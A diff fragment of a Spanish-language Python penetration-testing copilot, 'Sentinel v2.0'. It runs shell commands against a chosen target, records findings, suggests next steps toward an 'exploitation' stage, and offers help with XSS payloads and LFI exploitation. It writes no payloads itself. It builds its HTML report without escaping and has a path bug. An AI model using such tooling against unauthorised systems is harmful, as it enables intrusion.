+        summary = "📊 **Hallazgos**:\n"
+        for f in SESSION["findings"][-10:]:
+            if f["type"] == "port":
+                summary += f"- Puerto {f['port']}: {f['name']} ({f['risk']})\n"
+            else:
+                summary += f"- {f.get('tech', 'nuevo')} ({f['risk']})\n"
+        return summary
+    else:
+        return (
+            "No tengo una respuesta específica, pero puedo ayudarte si me das más contexto.\n"
+            "• Ej: `script para xmlrpc`\n"
+            "• Ej: `payload xss`\n"
+            "• Ej: `cómo explotar LFI en este output?`\n"
+            "¿Quieres analizar una salida? Pégala."
+        )
+
+
+
+def generar_demo_visual():
+    html = """<!DOCTYPE html>
+<html>
+<head>
+    <title>🔍 Demo de Seguridad - Sentinel</title>
+    <style>
+        body { font-family: Arial, sans-serif; background: #1e1e1e; color: white; padding: 20px; }
+        .card { background: #2e2e2e; margin: 10px 0; padding: 15px; border-radius: 8px; }
+        .critical { border-left: 4px solid #ff4d4d; }
+        .high { border-left: 4px solid #ff9900; }
+        .medium { border-left: 4px solid #ffcc00; }
+        .low { border-left: 4px solid #66cc66; }
+        .info { border-left: 4px solid #4d94ff; }
+        code { background: #000; padding: 2px 6px; border-radius: 4px; }
+        h1 { color: #ffcc00; }
+    </style>
+</head>
+<body>
+    <h1>🛡️ Hallazgos de Seguridad Detectados</h1>
+    <p><i>Generado automáticamente por Sentinel v2.0</i></p>
+"""
+    if not SESSION["findings"]:
+        html += "<p>🔍 No se detectaron vulnerabilidades en esta sesión.</p>"
+    else:
+        for f in SESSION["findings"]:
+            risk = f.get("risk", "low")
+            risk_class = risk if risk in ["critical", "high", "medium", "low"] else "info"
+            tech = f.get("tech", f.get("name", "Hallazgo"))
+            note = f.get("note", f.get("action", "Requiere análisis manual"))
+            cmd = f.get('command', 'N/A')
+            html += f"""
+    <div class="card {risk_class}">
+        <h3>{tech}</h3>
+        <p><b>Riesgo:</b> {risk.capitalize()}</p>
+        <p><b>Recomendación:</b> {note}</p>
+        <p><b>Comando relacionado:</b> <code>{cmd}</code></p>
+    </div>
+"""
+    html += """
+</body>
+</html>
+"""
+    demo_path = os.path.expanduser("~/sentinel-demo.html")
+    with open(demo_path, "w") as f:
+        f.write(html)
+    return f"✅ Demo visual generada: {demo_path}\n📁 Abre en tu navegador para compartir con stakeholders."
+  
+
+
+def print_banner():
+    print("\033[1;35m╔══════════════════════════════════════╗\033[0m")
+    print("\033[1;35m║           🛡️  SENTINEL v2.0         ║\033[0m")
+    print("\033[1;35m║   IA + Observador + Modo Experto     ║\033[0m")
+    print("\033[1;35m╚══════════════════════════════════════╝\033[0m")
+    if USE_GUI:
+        print(" Modo GUI activado. Ejecutando observador visual...\n")
+    else:
+        print(" Usa '--gui' para activar el modo observador visual.\n")
+
+
+
+def main_shell():
+    print_banner()
+    if USE_GUI:
+        print("\033[1;35m🛡️  Sentinel Shell Activado (Modo Observador)\033[0m")
+    else:
+        print("Escribe comandos, pega salidas o pide ayuda. Todo en español técnico.\n")
+
+    try:
+        while True:
+            cwd = os.getcwd().replace(os.path.expanduser("~"), "~")
+            symbol = "👁️" if USE_GUI else "🛡️"
+            prompt = f"\033[1;32m[{symbol}]\033[0m\033[1;36m{cwd}\033[0m$ "
+            try:
+                user_input = input(prompt).strip()
+            except (EOFError, KeyboardInterrupt):
+                save_session()
+                print("\n\n👋 Copiloto desconectado. Trabajo bien hecho.")
+                break
+
+            if not user_input:
+                continue
+
+            if user_input.lower() in ["salir", "exit", "quit"]:
+                save_session()
+                print("👋 Copiloto desconectado. Trabajo bien hecho.")
+                break
+
+            if user_input.startswith("configurar api "):
+                key = user_input.split(" ", 2)[2]
+                os.makedirs(os.path.dirname("~/.sentinel/api_key"), exist_ok=True)
+                key_path = os.path.expanduser("~/.sentinel/api_key")
+                with open(key_path, "w") as f:
+                    f.write(key)
+                os.chmod(key_path, 0o600)
+                global OPENAI_API_KEY
+                OPENAI_API_KEY = key
+                print("✅ Clave de API guardada y actualizada.")
+                continue
+
+            if user_input.startswith("objetivo "):
+                target = user_input.split(" ", 1)[1]
+                SESSION["target"] = target
+                print(f"🎯 Objetivo establecido: \033[1;33m{target}\033[0m")
+                continue
+
+            if is_system_command(user_input):
+                output = execute_command(user_input)
+                if output:
+                    print(output, end="")
+                findings = analyze_output_local(user_input, output)
+                SESSION["last_command"] = user_input
+                SESSION["last_output"] = output[:2000]
+
+                
+                for f in findings:
+                    print(f"\033[1;33m🔍 Hallazgo: {f.get('name') or f.get('tech', 'nuevo')} ({f.get('risk', 'medio')})\033[0m")
+
+                
+                suggestions = suggest_next_steps(findings)
+                for s in suggestions:
+                    print(f"\033[1;36m{s}\033[0m")
+
+                
+                if USE_GUI and SESSION["gui_active"]:
+                    for f in findings:
+                        SESSION["gui_queue"].append(f)
+
+                
+                if "80/tcp" in output or "443/tcp" in output or "http" in output.lower():
+                    SESSION["stage"] = "web-recon"
+                if "22/tcp" in output:
+                    SESSION["stage"] = "service-analysis"
+                if "critical" in [f.get("risk") for f in findings]:
+                    SESSION["stage"] = "exploitation"
+                continue
+
+            
+            if user_input.strip().lower() == "demo":
+                response = generar_demo_visual()
+                print("\033[1;32m" + response + "\033[0m\n")
+                continue
+
+            
+            expert_response = generate_expert_response(user_input)
+            if expert_response:
+                print("\033[1;32m" + expert_response + "\033[0m\n")
+            else:
+                response = query_llm_fallback(user_input)
+                print("\033[1;33m💬 Sentinel:\033[0m\n" + response + "\n")
+
+    except Exception as e:
+        save_session()
+        print(f"\n[!] Error crítico: {e}")
+
+
+if __name__ == "__main__":
+    if USE_GUI:
+        threading.Thread(target=run_gui, daemon=True).start()
+        time.sleep(1.2)
+    main_shell()
